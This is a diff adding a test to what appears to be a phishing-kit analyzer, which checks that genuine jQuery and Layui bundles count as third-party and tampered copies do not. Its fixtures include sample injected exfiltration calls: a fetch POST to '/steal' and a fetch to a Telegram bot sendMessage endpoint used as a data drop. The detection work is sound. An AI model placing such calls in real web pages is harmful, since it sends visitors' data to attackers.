@@ -347,4 +347,23 @@ describe("third-party scripts by name", () => {
 		// Next.js's client router: its modules have no library signature, but no build puts the app's code there.
 		expect(thirdPartyScript("https://kit-test.com/_next/static/chunks/main-6112f8dc20a72f47.js", null)).toBe("Next.js main chunk");
 	});
+
+	test("unmodified standalone single-IIFE jQuery and Layui layer distributions are third-party, while tampered or appended copies stay the kit's", () => {
+		const jquery = `/*! jQuery v3.5.1 */ !function(e, t) { "use strict"; var S = function(){}; S.expando = "jQuery351"; S.isReady = true; S.ajaxTransport = function(){}; S.noConflict = function(){ return S; }; e.jQuery = e.$ = S; }(window, function(){});`;
+		const crockfordJquery = `(function(e, t) { var S = { expando: "jQuery351", isReady: true, ajaxTransport: function(){}, noConflict: function(){} }; e.jQuery = S; }(window));`;
+		const layer = `/*! layer-v3.5.1 */\n;!function(e, t) { "use strict"; var cls = "layui-layer layer-anim", css = "theme/default/layer.css"; e.layer = { cls: cls, css: css }; }(window);`;
+
+		expect(thirdPartyBundle(jquery)).toBe("jquery");
+		expect(thirdPartyBundle(crockfordJquery)).toBe("jquery");
+		expect(thirdPartyBundle(layer)).toBe("layui-layer");
+
+		// Appending or prepending kit code breaks the single-IIFE shape.
+		expect(thirdPartyBundle(`${jquery}\nfetch("/steal", { method: "POST" });`)).toBeUndefined();
+		expect(thirdPartyBundle(`var k = 1;\n${layer}`)).toBeUndefined();
+		// A Telegram drop or obfuscated payload injected inside the IIFE disqualifies it.
+		expect(thirdPartyBundle(jquery.replace("S.isReady = true;", 'S.isReady = true; fetch("https://api.telegram.org/bot1:A/sendMessage");'))).toBeUndefined();
+		expect(thirdPartyBundle(layer.replace("e.layer =", "var _0x1a2b = 1; e.layer ="))).toBeUndefined();
+		// Comments mentioning library internals do not make a kit script a library.
+		expect(thirdPartyBundle(`!function(e){/* jQuery noConflict expando isReady ajaxTransport */ e.steal = 1;}(window);`)).toBeUndefined();
+	});
 });
